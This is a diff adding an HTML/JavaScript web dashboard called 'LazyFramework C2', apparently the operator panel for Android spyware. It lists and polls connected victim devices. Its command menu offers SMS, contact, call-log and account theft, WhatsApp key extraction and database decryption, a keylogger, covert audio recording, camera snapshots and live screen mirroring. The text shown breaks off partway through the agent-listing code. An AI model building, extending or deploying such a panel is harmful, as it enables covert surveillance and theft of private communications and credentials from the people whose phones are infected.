@@ -1,0 +1,1936 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LazyFramework C2 - Dashboard</title>
+    <style>
+        /* ==================== RESET & BASE ==================== */
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        
+        :root {
+            --bg-primary: #0a0e17;
+            --bg-secondary: #111827;
+            --bg-card: #1a2332;
+            --bg-card-hover: #243044;
+            --bg-table: #0d1520;
+            --bg-table-hover: #1a2332;
+            --bg-input: #0d1520;
+            --bg-modal: #111827;
+            
+            --text-primary: #e8edf5;
+            --text-secondary: #94a3b8;
+            --text-muted: #64748b;
+            
+            --border-color: #1e2d45;
+            --border-hover: #334e6e;
+            
+            --shadow: 0 4px 24px rgba(0, 0, 0, 0.4);
+            
+            --blue: #3b82f6;
+            --blue-dark: #1d4ed8;
+            --green: #22c55e;
+            --green-dark: #16a34a;
+            --red: #ef4444;
+            --red-dark: #dc2626;
+            --orange: #f59e0b;
+            --orange-dark: #d97706;
+            --purple: #8b5cf6;
+            --pink: #ec4899;
+            --pink-dark: #db2777;
+            
+            --gradient-nav: linear-gradient(135deg, #0f172a 0%, #1e293b 100%);
+            --gradient-card: linear-gradient(135deg, #1a2332 0%, #243044 100%);
+        }
+
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: var(--bg-primary);
+            color: var(--text-primary);
+            min-height: 100vh;
+        }
+
+        /* ==================== SCROLLBAR ==================== */
+        ::-webkit-scrollbar { width: 8px; height: 8px; }
+        ::-webkit-scrollbar-track { background: var(--bg-secondary); border-radius: 4px; }
+        ::-webkit-scrollbar-thumb { background: var(--border-color); border-radius: 4px; }
+        ::-webkit-scrollbar-thumb:hover { background: var(--border-hover); }
+
+        /* ==================== NAVBAR ==================== */
+        .navbar {
+            background: var(--gradient-nav);
+            padding: 16px 30px;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            border-bottom: 1px solid var(--border-color);
+            position: sticky;
+            top: 0;
+            z-index: 100;
+            backdrop-filter: blur(10px);
+        }
+        .navbar h1 {
+            font-size: 24px;
+            font-weight: 700;
+            background: linear-gradient(135deg, #60a5fa, #a78bfa);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+        }
+        .navbar h1 span {
+            -webkit-text-fill-color: var(--text-secondary);
+            font-weight: 300;
+        }
+        .navbar-right {
+            display: flex;
+            gap: 20px;
+            align-items: center;
+        }
+        .status-badge {
+            background: var(--green-dark);
+            padding: 6px 16px;
+            border-radius: 20px;
+            font-size: 12px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            color: white;
+            font-weight: 500;
+        }
+        .status-badge .dot {
+            width: 8px;
+            height: 8px;
+            background: #fff;
+            border-radius: 50%;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+        @keyframes pulse {
+            0%, 100% { opacity: 1; transform: scale(1); }
+            50% { opacity: 0.5; transform: scale(0.8); }
+        }
+        .logout-btn {
+            background: rgba(239, 68, 68, 0.15);
+            color: var(--red);
+            border: 1px solid rgba(239, 68, 68, 0.2);
+            padding: 8px 18px;
+            border-radius: 8px;
+            cursor: pointer;
+            transition: all 0.3s;
+            font-size: 14px;
+            font-weight: 500;
+        }
+        .logout-btn:hover {
+            background: rgba(239, 68, 68, 0.25);
+            border-color: var(--red);
+            transform: translateY(-1px);
+        }
+
+        /* ==================== CONTAINER ==================== */
+        .container {
+            max-width: 1440px;
+            margin: 20px auto;
+            padding: 0 20px;
+        }
+
+        /* ==================== STATS ==================== */
+        .stats {
+            display: grid;
+            grid-template-columns: repeat(auto-fit, minmax(180px, 1fr));
+            gap: 16px;
+            margin-bottom: 30px;
+        }
+        .stat-card {
+            background: var(--gradient-card);
+            padding: 20px 24px;
+            border-radius: 12px;
+            border: 1px solid var(--border-color);
+            transition: all 0.3s;
+            position: relative;
+            overflow: hidden;
+        }
+        .stat-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            right: 0;
+            height: 3px;
+            background: var(--blue);
+            opacity: 0.6;
+        }
+        .stat-card:hover {
+            transform: translateY(-4px);
+            border-color: var(--border-hover);
+            box-shadow: var(--shadow);
+        }
+        .stat-card h3 {
+            color: var(--text-secondary);
+            font-size: 12px;
+            font-weight: 600;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 6px;
+        }
+        .stat-card .number {
+            font-size: 32px;
+            font-weight: 700;
+            color: var(--text-primary);
+        }
+        .stat-card .sub {
+            font-size: 12px;
+            color: var(--text-muted);
+            margin-top: 4px;
+        }
+        .stat-card.green::before { background: var(--green); }
+        .stat-card.orange::before { background: var(--orange); }
+        .stat-card.purple::before { background: var(--purple); }
+        .stat-card.pink::before { background: var(--pink); }
+
+        /* ==================== SECTION HEADER ==================== */
+        .section-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 16px;
+            flex-wrap: wrap;
+            gap: 10px;
+        }
+        .section-header h2 {
+            font-size: 20px;
+            font-weight: 600;
+            color: var(--text-primary);
+        }
+        .section-header .actions {
+            display: flex;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        /* ==================== BUTTONS ==================== */
+        .btn {
+            background: var(--blue);
+            color: white;
+            border: none;
+            padding: 8px 16px;
+            border-radius: 8px;
+            cursor: pointer;
+            font-size: 13px;
+            font-weight: 500;
+            transition: all 0.3s;
+            display: inline-flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .btn:hover {
+            background: var(--blue-dark);
+            transform: translateY(-2px);
+            box-shadow: 0 4px 16px rgba(59, 130, 246, 0.3);
+        }
+        .btn:active { transform: translateY(0); }
+        .btn-sm { padding: 5px 12px; font-size: 12px; }
+        .btn-success { background: var(--green); }
+        .btn-success:hover { background: var(--green-dark); box-shadow: 0 4px 16px rgba(34, 197, 94, 0.3); }
+        .btn-danger { background: var(--red); }
+        .btn-danger:hover { background: var(--red-dark); box-shadow: 0 4px 16px rgba(239, 68, 68, 0.3); }
+        .btn-warning { background: var(--orange); }
+        .btn-warning:hover { background: var(--orange-dark); box-shadow: 0 4px 16px rgba(245, 158, 11, 0.3); }
+        .btn-pink { background: var(--pink); }
+        .btn-pink:hover { background: var(--pink-dark); box-shadow: 0 4px 16px rgba(236, 72, 153, 0.3); }
+        .btn-outline {
+            background: transparent;
+            color: var(--text-secondary);
+            border: 1px solid var(--border-color);
+        }
+        .btn-outline:hover {
+            background: var(--bg-card);
+            color: var(--text-primary);
+            border-color: var(--border-hover);
+            box-shadow: none;
+        }
+        .btn-ghost {
+            background: transparent;
+            color: var(--text-secondary);
+        }
+        .btn-ghost:hover {
+            background: var(--bg-card);
+            color: var(--text-primary);
+        }
+
+        /* ==================== AGENTS TABLE ==================== */
+        .agents-table {
+            background: var(--bg-card);
+            border-radius: 12px;
+            overflow: hidden;
+            border: 1px solid var(--border-color);
+            margin-bottom: 30px;
+        }
+        .agents-table table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+        .agents-table thead {
+            background: var(--bg-secondary);
+            border-bottom: 1px solid var(--border-color);
+        }
+        .agents-table th {
+            padding: 14px 16px;
+            text-align: left;
+            font-weight: 600;
+            font-size: 12px;
+            color: var(--text-secondary);
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+        .agents-table td {
+            padding: 14px 16px;
+            border-bottom: 1px solid var(--border-color);
+            vertical-align: middle;
+            font-size: 14px;
+            color: var(--text-primary);
+        }
+        .agents-table tr:hover td {
+            background: var(--bg-table-hover);
+        }
+        .agents-table tr:last-child td { border-bottom: none; }
+        .agents-table .agent-id {
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+            color: var(--text-secondary);
+            background: var(--bg-input);
+            padding: 2px 10px;
+            border-radius: 6px;
+            border: 1px solid var(--border-color);
+        }
+        .agents-table .agent-id:hover {
+            border-color: var(--border-hover);
+        }
+        .status-online {
+            color: var(--green);
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .status-online::before {
+            content: '';
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            background: var(--green);
+            border-radius: 50%;
+            animation: pulse 1.5s ease-in-out infinite;
+        }
+        .status-offline {
+            color: var(--text-muted);
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+        .status-offline::before {
+            content: '';
+            display: inline-block;
+            width: 8px;
+            height: 8px;
+            background: var(--text-muted);
+            border-radius: 50%;
+        }
+
+        /* ==================== TABLE CHECKBOX ==================== */
+        .agents-table input[type="checkbox"] {
+            accent-color: var(--blue);
+            width: 16px;
+            height: 16px;
+            cursor: pointer;
+        }
+
+        /* ==================== ACTION BUTTONS ==================== */
+        .action-buttons {
+            display: flex;
+            gap: 4px;
+            flex-wrap: wrap;
+        }
+        .action-buttons button {
+            background: var(--bg-input);
+            color: var(--text-secondary);
+            border: 1px solid var(--border-color);
+            padding: 4px 10px;
+            border-radius: 6px;
+            cursor: pointer;
+            font-size: 11px;
+            transition: all 0.2s;
+        }
+        .action-buttons button:hover {
+            background: var(--blue);
+            color: white;
+            border-color: var(--blue);
+            transform: translateY(-1px);
+        }
+        .action-buttons button.cmd {
+            background: var(--blue);
+            color: white;
+            border-color: var(--blue);
+        }
+        .action-buttons button.cmd:hover {
+            background: var(--blue-dark);
+            border-color: var(--blue-dark);
+        }
+        .action-buttons button.ping {
+            background: var(--bg-input);
+            color: var(--text-secondary);
+        }
+        .action-buttons button.ping:hover {
+            background: var(--text-secondary);
+            color: var(--bg-primary);
+            border-color: var(--text-secondary);
+        }
+        .action-buttons button.mirror-start {
+            background: var(--pink);
+            color: white;
+            border-color: var(--pink);
+        }
+        .action-buttons button.mirror-start:hover {
+            background: var(--pink-dark);
+            border-color: var(--pink-dark);
+        }
+        .action-buttons button.mirror-stop {
+            background: var(--red);
+            color: white;
+            border-color: var(--red);
+        }
+        .action-buttons button.mirror-stop:hover {
+            background: var(--red-dark);
+            border-color: var(--red-dark);
+        }
+        .action-buttons button.mirror-active {
+            background: var(--green);
+            color: white;
+            border-color: var(--green);
+            animation: pulse-bg 1.5s ease-in-out infinite;
+        }
+        @keyframes pulse-bg {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.6; }
+        }
+
+        /* ==================== MODAL ==================== */
+        .modal {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.75);
+            z-index: 1000;
+            align-items: center;
+            justify-content: center;
+            backdrop-filter: blur(8px);
+        }
+        .modal.active { display: flex; }
+        .modal-content {
+            background: var(--bg-modal);
+            padding: 30px;
+            border-radius: 16px;
+            max-width: 900px;
+            width: 95%;
+            max-height: 85vh;
+            overflow-y: auto;
+            border: 1px solid var(--border-color);
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.5);
+            animation: slideIn 0.3s ease;
+        }
+        @keyframes slideIn {
+            from { opacity: 0; transform: translateY(-30px) scale(0.95); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+        .modal-header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 20px;
+            padding-bottom: 15px;
+            border-bottom: 1px solid var(--border-color);
+        }
+        .modal-header h2 {
+            font-size: 22px;
+            color: var(--text-primary);
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        .modal-close {
+            cursor: pointer;
+            font-size: 28px;
+            color: var(--text-muted);
+            transition: color 0.2s;
+            line-height: 1;
+        }
+        .modal-close:hover { color: var(--text-primary); }
+
+        /* ==================== FORM ==================== */
+        .form-group {
+            margin-bottom: 18px;
+        }
+        .form-group label {
+            display: block;
+            margin-bottom: 6px;
+            font-weight: 600;
+            color: var(--text-secondary);
+            font-size: 14px;
+        }
+        .form-group label .required {
+            color: var(--red);
+            margin-left: 2px;
+        }
+        .form-group input,
+        .form-group textarea,
+        .form-group select {
+            width: 100%;
+            padding: 10px 14px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-color);
+            border-radius: 8px;
+            font-size: 14px;
+            color: var(--text-primary);
+            transition: all 0.2s;
+            font-family: inherit;
+        }
+        .form-group input:focus,
+        .form-group textarea:focus,
+        .form-group select:focus {
+            outline: none;
+            border-color: var(--blue);
+            box-shadow: 0 0 0 3px rgba(59, 130, 246, 0.15);
+        }
+        .form-group input::placeholder,
+        .form-group textarea::placeholder {
+            color: var(--text-muted);
+        }
+        .form-group textarea {
+            resize: vertical;
+            min-height: 80px;
+            font-family: 'Courier New', monospace;
+            font-size: 13px;
+        }
+        .form-group select option {
+            background: var(--bg-input);
+            color: var(--text-primary);
+        }
+        .form-group .hint {
+            font-size: 12px;
+            color: var(--text-muted);
+            margin-top: 4px;
+        }
+        .modal-actions {
+            display: flex;
+            justify-content: flex-end;
+            gap: 10px;
+            margin-top: 20px;
+            padding-top: 15px;
+            border-top: 1px solid var(--border-color);
+        }
+
+        /* ==================== RESULTS ==================== */
+        .result-item {
+            padding: 16px;
+            background: var(--bg-secondary);
+            border-radius: 10px;
+            margin-bottom: 12px;
+            border-left: 4px solid var(--blue);
+            border: 1px solid var(--border-color);
+        }
+        .result-item .header {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 10px;
+            flex-wrap: wrap;
+            gap: 5px;
+        }
+        .result-item .command {
+            font-weight: 600;
+            color: var(--blue);
+            font-size: 14px;
+            font-family: monospace;
+        }
+        .result-item .time {
+            color: var(--text-muted);
+            font-size: 12px;
+        }
+        .result-item .content {
+            background: var(--bg-input);
+            padding: 12px;
+            border-radius: 6px;
+            font-family: 'Courier New', monospace;
+            font-size: 12px;
+            max-height: 250px;
+            overflow-y: auto;
+            white-space: pre-wrap;
+            word-break: break-all;
+            border: 1px solid var(--border-color);
+            color: var(--text-secondary);
+        }
+        .result-item .content .status-success { color: var(--green); }
+        .result-item .content .status-error { color: var(--red); }
+        .result-item .content .status-warning { color: var(--orange); }
+
+        /* ==================== GALLERY ==================== */
+        .gallery-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(200px, 1fr));
+            gap: 16px;
+            margin-top: 15px;
+        }
+        .gallery-item {
+            background: var(--bg-secondary);
+            border: 1px solid var(--border-color);
+            border-radius: 10px;
+            padding: 12px;
+            text-align: center;
+            transition: all 0.3s;
+        }
+        .gallery-item:hover {
+            transform: translateY(-4px);
+            border-color: var(--border-hover);
+            box-shadow: var(--shadow);
+        }
+        .gallery-item img {
+            width: 100%;
+            height: 160px;
+            object-fit: cover;
+            border-radius: 6px;
+            cursor: pointer;
+            background: var(--bg-input);
+        }
+        .gallery-item .info {
+            font-size: 12px;
+            margin-top: 8px;
+            color: var(--text-muted);
+        }
+        .gallery-item .info .filename {
+            font-weight: 600;
+            color: var(--text-secondary);
+            word-break: break-all;
+        }
+        .gallery-item .info .size {
+            color: var(--text-muted);
+        }
+        .file-icon {
+            font-size: 48px;
+            padding: 30px 0;
+        }
+
+        /* ==================== MIRROR ==================== */
+        .mirror-container {
+            background: #000;
+            border-radius: 12px;
+            padding: 16px;
+            border: 1px solid var(--border-color);
+            position: relative;
+        }
+        .mirror-container .mirror-frame {
+            width: 100%;
+            max-height: 600px;
+            object-fit: contain;
+            border-radius: 8px;
+            background: #000;
+        }
+        .mirror-container .mirror-overlay {
+            position: absolute;
+            top: 12px;
+            right: 16px;
+            background: rgba(0, 0, 0, 0.8);
+            color: white;
+            padding: 4px 14px;
+            border-radius: 20px;
+            font-size: 11px;
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            border: 1px solid rgba(255,255,255,0.1);
+        }
+        .mirror-container .mirror-overlay .dot {
+            width: 6px;
+            height: 6px;
+            background: var(--green);
+            border-radius: 50%;
+            animation: pulse 1s ease-in-out infinite;
+        }
+        .mirror-controls {
+            display: flex;
+            gap: 10px;
+            margin-top: 12px;
+            flex-wrap: wrap;
+        }
+
+        /* ==================== STEPS / INSTRUCTION ==================== */
+        .steps-box {
+            padding: 20px;
+            background: rgba(59, 130, 246, 0.08);
+            border-radius: 10px;
+            border-left: 4px solid var(--blue);
+            margin-bottom: 15px;
+            border: 1px solid rgba(59, 130, 246, 0.15);
+        }
+        .steps-box h4 {
+            color: var(--text-primary);
+            margin-bottom: 10px;
+        }
+        .steps-box ol {
+            margin-left: 20px;
+            line-height: 1.8;
+            color: var(--text-secondary);
+        }
+        .steps-box ol li {
+            color: var(--text-secondary);
+        }
+        .steps-box .highlight {
+            background: rgba(59, 130, 246, 0.15);
+            padding: 2px 10px;
+            border-radius: 4px;
+            font-weight: 600;
+            color: var(--blue);
+            font-family: monospace;
+        }
+
+        /* ==================== SPINNER ==================== */
+        .spinner {
+            display: inline-block;
+            width: 28px;
+            height: 28px;
+            border: 3px solid var(--border-color);
+            border-top: 3px solid var(--blue);
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .loading-text {
+            display: flex;
+            align-items: center;
+            gap: 14px;
+            color: var(--text-secondary);
+            padding: 30px;
+            justify-content: center;
+        }
+
+        /* ==================== TABS ==================== */
+        .tabs {
+            display: flex;
+            gap: 0;
+            margin-bottom: 20px;
+            border-bottom: 1px solid var(--border-color);
+            flex-wrap: wrap;
+        }
+        .tab {
+            padding: 10px 20px;
+            cursor: pointer;
+            border-bottom: 3px solid transparent;
+            font-weight: 500;
+            color: var(--text-secondary);
+            transition: all 0.2s;
+            font-size: 14px;
+        }
+        .tab:hover {
+            color: var(--text-primary);
+            background: var(--bg-secondary);
+        }
+        .tab.active {
+            color: var(--blue);
+            border-bottom-color: var(--blue);
+            background: var(--bg-secondary);
+        }
+        .tab-content {
+            display: none;
+        }
+        .tab-content.active {
+            display: block;
+        }
+
+        /* ==================== RESPONSIVE ==================== */
+        @media (max-width: 768px) {
+            .navbar {
+                flex-direction: column;
+                gap: 10px;
+                padding: 14px 20px;
+            }
+            .navbar-right {
+                width: 100%;
+                justify-content: space-between;
+            }
+            .stats {
+                grid-template-columns: repeat(2, 1fr);
+            }
+            .stat-card .number {
+                font-size: 24px;
+            }
+            .agents-table {
+                overflow-x: auto;
+            }
+            .agents-table table {
+                font-size: 13px;
+                min-width: 700px;
+            }
+            .agents-table th,
+            .agents-table td {
+                padding: 10px 12px;
+            }
+            .action-buttons {
+                gap: 3px;
+            }
+            .action-buttons button {
+                padding: 3px 7px;
+                font-size: 10px;
+            }
+            .modal-content {
+                padding: 20px;
+                max-width: 100%;
+                margin: 10px;
+                max-height: 90vh;
+            }
+            .gallery-grid {
+                grid-template-columns: repeat(auto-fill, minmax(150px, 1fr));
+            }
+            .section-header {
+                flex-direction: column;
+                align-items: stretch;
+            }
+            .section-header .actions {
+                justify-content: stretch;
+            }
+            .section-header .actions .btn {
+                flex: 1;
+                justify-content: center;
+            }
+            .mirror-container .mirror-frame {
+                max-height: 300px;
+            }
+        }
+        @media (max-width: 480px) {
+            .stats {
+                grid-template-columns: 1fr;
+            }
+            .modal-actions {
+                flex-direction: column;
+            }
+            .modal-actions .btn {
+                justify-content: center;
+            }
+            .tabs .tab {
+                padding: 8px 12px;
+                font-size: 12px;
+            }
+        }
+
+        /* ==================== UTILITY ==================== */
+        .text-center { text-align: center; }
+        .text-muted { color: var(--text-muted); }
+        .mt-10 { margin-top: 10px; }
+        .mb-10 { margin-bottom: 10px; }
+        .flex { display: flex; }
+        .flex-center { display: flex; align-items: center; justify-content: center; }
+        .gap-10 { gap: 10px; }
+        .gap-5 { gap: 5px; }
+        .flex-wrap { flex-wrap: wrap; }
+        .w-100 { width: 100%; }
+
+        /* ==================== EMPTY STATE ==================== */
+        .empty-state {
+            text-align: center;
+            padding: 40px;
+            color: var(--text-muted);
+        }
+        .empty-state .icon {
+            font-size: 56px;
+            margin-bottom: 12px;
+        }
+        .empty-state strong {
+            color: var(--text-secondary);
+            font-size: 16px;
+        }
+
+        /* ==================== FOOTER ==================== */
+        .footer {
+            text-align: center;
+            padding: 20px;
+            color: var(--text-muted);
+            font-size: 12px;
+            border-top: 1px solid var(--border-color);
+            margin-top: 20px;
+        }
+        .footer a {
+            color: var(--blue);
+            text-decoration: none;
+        }
+        .footer a:hover {
+            text-decoration: underline;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ==================== NAVBAR ==================== -->
+    <nav class="navbar">
+        <h1>🎯 LazyFramework <span>C2</span></h1>
+        <div class="navbar-right">
+            <div class="status-badge" id="serverStatus">
+                <span class="dot"></span> Online
+            </div>
+            <button class="logout-btn" onclick="logout()">🚪 Logout</button>
+        </div>
+    </nav>
+
+    <!-- ==================== MAIN CONTAINER ==================== -->
+    <div class="container">
+
+        <!-- Stats -->
+        <div class="stats">
+            <div class="stat-card">
+                <h3>👥 Connected Agents</h3>
+                <div class="number" id="agentCount">0</div>
+                <div class="sub">Online & ready</div>
+            </div>
+            <div class="stat-card orange">
+                <h3>⏳ Pending Commands</h3>
+                <div class="number" id="pendingCount">0</div>
+                <div class="sub">Waiting for execution</div>
+            </div>
+            <div class="stat-card purple">
+                <h3>📊 Total Results</h3>
+                <div class="number" id="resultCount">0</div>
+                <div class="sub">Collected data</div>
+            </div>
+            <div class="stat-card pink">
+                <h3>🪞 Screen Mirror</h3>
+                <div class="number" id="mirrorCount">0</div>
+                <div class="sub">Frames captured</div>
+            </div>
+            <div class="stat-card green">
+                <h3>💾 Storage</h3>
+                <div class="number" id="storageCount">0</div>
+                <div class="sub">MB used</div>
+            </div>
+        </div>
+
+        <!-- Agents Section -->
+        <div class="section-header">
+            <h2>📡 Connected Agents</h2>
+            <div class="actions">
+                <button class="btn btn-ghost" onclick="refreshAgents()">🔄 Refresh</button>
+                <button class="btn btn-success" onclick="selectAllAgents()">✅ Select All</button>
+                <button class="btn btn-pink" onclick="openMirrorView()">🪞 Mirror View</button>
+                <button class="btn btn-outline" onclick="showHelp()">❓ Help</button>
+            </div>
+        </div>
+
+        <!-- Agents Table -->
+        <div class="agents-table">
+            <table>
+                <thead>
+                    <tr>
+                        <th style="width:30px;">
+                            <input type="checkbox" id="selectAllCheckbox" onchange="toggleAllAgents()">
+                        </th>
+                        <th>Agent ID</th>
+                        <th>Device</th>
+                        <th>Android</th>
+                        <th>Last Seen</th>
+                        <th>Status</th>
+                        <th>Mirror</th>
+                        <th style="min-width:280px;">Actions</th>
+                    </tr>
+                </thead>
+                <tbody id="agentsTableBody">
+                    <tr>
+                        <td colspan="8" class="text-center text-muted" style="padding:40px;">
+                            <div class="spinner"></div>
+                            <br><br>Loading agents...
+                        </td>
+                    </tr>
+                </tbody>
+            </table>
+        </div>
+
+        <!-- Footer -->
+        <div class="footer">
+            LazyFramework C2 v1.0 &bull; Built with ❤️ &bull;
+            <span id="serverTime"></span>
+        </div>
+    </div>
+
+    <!-- ==================== COMMAND MODAL ==================== -->
+    <div class="modal" id="commandModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>⚡ Execute Command</h2>
+                <span class="modal-close" onclick="closeModal('commandModal')">&times;</span>
+            </div>
+            <form id="commandForm" onsubmit="executeCommand(event)">
+                <input type="hidden" id="targetAgentId">
+
+                <div class="form-group">
+                    <label>Target Agent <span class="required">*</span></label>
+                    <input type="text" id="targetAgentDisplay" readonly style="background:var(--bg-input);font-family:monospace;color:var(--text-secondary);">
+                </div>
+
+                <div class="form-group">
+                    <label for="commandSelect">Command <span class="required">*</span></label>
+                    <select id="commandSelect" required>
+                        <option value="">— Select a command —</option>
+
+                        <optgroup label="📱 Device Information">
+                            <option value="GET_DEVICE_INFO">GET_DEVICE_INFO</option>
+                            <option value="GET_LOCATION">GET_LOCATION</option>
+                            <option value="GET_CLIPBOARD">GET_CLIPBOARD</option>
+                            <option value="GET_INSTALLED_APPS">GET_INSTALLED_APPS</option>
+                            <option value="GET_ACCOUNTS">GET_ACCOUNTS</option>
+                            <option value="GET_GOOGLE_ACCOUNTS">GET_GOOGLE_ACCOUNTS</option>
+                        </optgroup>
+
+                        <optgroup label="📂 Data Collection">
+                            <option value="GET_CONTACTS">GET_CONTACTS</option>
+                            <option value="GET_SMS">GET_SMS</option>
+                            <option value="GET_CALL_LOGS">GET_CALL_LOGS</option>
+                            <option value="GET_GALLERY">GET_GALLERY</option>
+                            <option value="GET_FILES_LIST">GET_FILES_LIST</option>
+                        </optgroup>
+
+                        <optgroup label="💬 WhatsApp">
+                            <option value="WA_INFO">WA_INFO</option>
+                            <option value="WA_CONTACTS">WA_CONTACTS</option>
+                            <option value="WA_CAPTURE_START">WA_CAPTURE_START</option>
+                            <option value="WA_CAPTURE_STOP">WA_CAPTURE_STOP</option>
+                            <option value="WA_CAPTURE_DUMP">WA_CAPTURE_DUMP</option>
+                            <option value="WA_CAPTURE_STATS">WA_CAPTURE_STATS</option>
+                            <option value="WA_CAPTURE_CLEAR">WA_CAPTURE_CLEAR</option>
+                            <option value="WA_BACKUP_INFO">WA_BACKUP_INFO</option>
+                            <option value="WA_EXTRACT_KEY">WA_EXTRACT_KEY</option>
+                            <option value="WA_DECRYPT_DB">WA_DECRYPT_DB</option>
+                        </optgroup>
+
+                        <optgroup label="🪞 Screen Mirror">
+                            <option value="SCREEN_START">🪞 SCREEN_START</option>
+                            <option value="SCREEN_STOP">⏹️ SCREEN_STOP</option>
+                            <option value="SCREEN_PAUSE">⏸️ SCREEN_PAUSE</option>
+                            <option value="SCREEN_RESUME">▶️ SCREEN_RESUME</option>
+                            <option value="SCREEN_INFO">ℹ️ SCREEN_INFO</option>
+                        </optgroup>
+
+                        <optgroup label="🎥 Media">
+                            <option value="RECORD_AUDIO">RECORD_AUDIO</option>
+                            <option value="STOP_RECORDING">STOP_RECORDING</option>
+                            <option value="CAMERA_SNAPSHOT">CAMERA_SNAPSHOT</option>
+                            <option value="SCREENSHOT">SCREENSHOT</option>
+                            <option value="SET_WALLPAPER">SET_WALLPAPER</option>
+                        </optgroup>
+
+                        <optgroup label="⌨️ Keylogger">
+                            <option value="KEYLOG_START">KEYLOG_START</option>
+                            <option value="KEYLOG_STOP">KEYLOG_STOP</option>
+                            <option value="KEYLOG_DUMP">KEYLOG_DUMP</option>
+                        </optgroup>
+
+                        <optgroup label="⚙️ Other">
+                            <option value="SHOW_TOAST">SHOW_TOAST</option>
+                            <option value="HELP">HELP</option>
+                        </optgroup>
+                    </select>
+                    <div class="hint">💡 Select a command to execute on the target agent</div>
+                </div>
+
+                <div class="form-group" id="paramsGroup">
+                    <label for="commandParams">Parameters <span style="color:var(--text-muted);font-weight:400;">(optional)</span></label>
+                    <textarea id="commandParams" placeholder='For SET_WALLPAPER: enter image URL or base64 data&#10;Example: https://example.com/image.jpg'></textarea>
+                    <div class="hint">📌 Used for commands like SET_WALLPAPER that require additional data</div>
+                </div>
+
+                <div class="modal-actions">
+                    <button type="button" class="btn btn-outline" onclick="closeModal('commandModal')">Cancel</button>
+                    <button type="submit" class="btn">🚀 Execute</button>
+                </div>
+            </form>
+        </div>
+    </div>
+
+    <!-- ==================== RESULTS MODAL ==================== -->
+    <div class="modal" id="resultsModal">
+        <div class="modal-content">
+            <div class="modal-header">
+                <h2>📊 Data Viewer</h2>
+                <span class="modal-close" onclick="closeModal('resultsModal')">&times;</span>
+            </div>
+            <div id="resultsContainer">
+                <div class="loading-text">
+                    <div class="spinner"></div>
+                    Loading...
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ==================== MIRROR MODAL ==================== -->
+    <div class="modal" id="mirrorModal">
+        <div class="modal-content" style="max-width:1000px;">
+            <div class="modal-header">
+                <h2>🪞 Screen Mirror</h2>
+                <span class="modal-close" onclick="closeModal('mirrorModal')">&times;</span>
+            </div>
+            <div id="mirrorContainer">
+                <div class="loading-text">
+                    <div class="spinner"></div>
+                    Loading mirror view...
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- ==================== JAVASCRIPT ==================== -->
+    <script>
+        // ==================== VARIABLES ====================
+        let currentAgentId = null;
+        let selectedAgents = new Set();
+        let autoRefreshInterval = null;
+        let mirrorRefreshInterval = null;
+        let currentMirrorAgent = null;
+
+        // ==================== INIT ====================
+        document.addEventListener('DOMContentLoaded', function() {
+            updateStats();
+            refreshAgents();
+            updateServerTime();
+
+            autoRefreshInterval = setInterval(function() {
+                updateStats();
+                refreshAgents();
+            }, 5000);
+
+            setInterval(updateServerTime, 1000);
+        });
+
+        // ==================== STATS ====================
+        function updateStats() {
+            fetch('/api/status')
+                .then(r => r.json())
+                .then(data => {
+                    document.getElementById('agentCount').textContent = data.agents_connected || 0;
+                    document.getElementById('pendingCount').textContent = data.pending_commands || 0;
+                    document.getElementById('resultCount').textContent = data.total_results || 0;
+                    document.getElementById('mirrorCount').textContent = data.screenshot_count || 0;
+
+                    fetch('/api/stats')
+                        .then(r => r.json())
+                        .then(stats => {
+                            document.getElementById('storageCount').textContent = (stats.total_storage_mb || 0).toFixed(1);
+                        })
+                        .catch(() => {
+                            document.getElementById('storageCount').textContent = '0';
+                        });
+                })
+                .catch(() => {});
+        }
+
+        function updateServerTime() {
+            document.getElementById('serverTime').textContent = new Date().toLocaleString();
+        }
+
+        // ==================== AGENTS ====================
+        function refreshAgents() {
+            fetch('/api/agents')
+                .then(r => r.json())
+                .then(agents => {
+                    const tbody = document.getElementById('agentsTableBody');
+
+                    if (!agents || agents.length === 0) {
+                        tbody.innerHTML = `
+                            <tr>
+                                <td colspan="8" class="empty-state">
+                                    <div class="icon">📡</div>
+                                    <strong>No agents connected</strong>
+                                    <br><span style="font-size:13px;">Waiting for agent to connect...</span>
+                                </td>
+                            </tr>
+                        `;
+                        return;
+                    }
+
+                    let html = '';
+                    agents.forEach(agent => {
+                        const isSelected = selectedAgents.has(agent.agent_id);
